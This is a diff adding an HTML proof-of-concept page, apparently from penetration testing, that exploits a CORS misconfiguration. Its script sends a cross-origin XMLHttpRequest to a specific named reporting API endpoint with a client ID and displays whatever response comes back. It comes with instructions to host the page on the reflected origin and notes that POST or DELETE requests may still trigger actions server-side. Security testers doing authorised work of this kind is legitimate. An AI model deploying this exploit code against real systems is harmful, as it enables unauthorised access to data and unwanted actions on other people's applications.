@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS POC (Credentials: False/Absent)</title>
+</head>
+<body>
+    <h1>CORS Exploit POC (Credentials: False/Absent)</h1>
+    <p>
+        This POC attempts to send a request to a vulnerable endpoint that reflects the Origin
+        header BUT sends 'Access-Control-Allow-Credentials: false' or omits it.
+    </p>
+    <p>
+        Reading the response containing sensitive, authenticated data should FAIL.
+        However, the request (especially POST/DELETE) might still reach the server and trigger an action.
+        Host this file on the origin that gets reflected (e.g., http://192.168.100.2).
+        You might need to be logged into 'vulnerable-app.com' for the action to succeed server-side, even if the browser blocks reading the response.
+    </p>
+    <button onclick="exploitCors()">Send Request (Expect Read Failure)</button>
+    <hr>
+    <h2>Result:</h2>
+    <pre id="result">Click the button to start...</pre>
+
+    <script>
+        function exploitCors() {
+            // --- CONFIGURATION ---
+            // !!! Replace with the actual URL of the vulnerable function !!!
+            var vulnerableUrl = "https://qa-reportshub.stohrm.com/api/AssignedReports?clientId=129&CountryId=&categoryId=&Page=1&PageSize=5&SortField=Report%20Name&SortOrder=asc";
+             // Change to 'POST' or other methods if needed
+            var method = 'GET';
+            // Add data for POST requests if applicable
+            var postData = null; // Example: JSON.stringify({ key: 'value' });
+            // --- END CONFIGURATION ---
+
+            var resultDiv = document.getElementById("result");
+            resultDiv.textContent = "Attempting " + method + " request to: " + vulnerableUrl + "\n";
+            resultDiv.textContent += "Expecting Credentials: false or absent\n";
+
+            var xhr = new XMLHttpRequest();
+            xhr.open(method, vulnerableUrl, true);
+
+            // !!! Crucial difference from POC 1 !!!
+            // We are NOT setting xhr.withCredentials = true (it defaults to false).
+            // If we did set it to true, the browser would likely block the request
+            // entirely because the server doesn't send ACAC:true.
+            // xhr.withCredentials = false; // Explicitly false (default)
+
+            // If it's a POST request with JSON data
+            // if (method === 'POST' && postData) {
+            //     xhr.setRequestHeader('Content-Type', 'application/json;charset=UTF-8');
+            // }
+
+            xhr.onreadystatechange = function() {
+                if (xhr.readyState == 4) {
+                    resultDiv.textContent += "Request complete. Status: " + xhr.status + "\n";
+                    // We usually DON'T expect to read the response body successfully
+                    // if the endpoint requires authentication, because cookies weren't sent
+                    // OR if we tried sending cookies (withCredentials=true) and ACAC wasn't true.
+                    resultDiv.textContent += "Response Text (may be blocked by browser or empty if request failed authentication):\n\n";
+                    resultDiv.textContent += escapeHTML(xhr.responseText || "[No response text / Blocked]");
+                    resultDiv.textContent += "\n\nCheck browser console (F12 -> Console/Network). A CORS error related to credentials might appear if withCredentials was true. If false, the request might succeed server-side but without auth, or fail silently client-side regarding reading.";
+                    resultDiv.textContent += "\nCrucially, check the Network tab to see if the request was SENT successfully (e.g., 200 OK status) even if the response body isn't readable here.";
+                }
+            };
+
+            xhr.onerror = function() {
+                // This often triggers if the browser blocks the request due to CORS policy
+                resultDiv.textContent += "Request failed. Likely a network error OR a CORS block.\n";
+                resultDiv.textContent += "Check browser console (F12 -> Console/Network) for specific CORS errors (e.g., credentials mismatch).\n";
+            };
+
+            resultDiv.textContent += "Sending request with withCredentials=false (default)...\n";
+            xhr.send(postData);
+        }
+
+        // Basic HTML escaping
+        function escapeHTML(str) {
+            var div = document.createElement('div');
+            div.appendChild(document.createTextNode(str || ""));
+            return div.innerHTML;
+        }
+    </script>
+</body>
+</html>
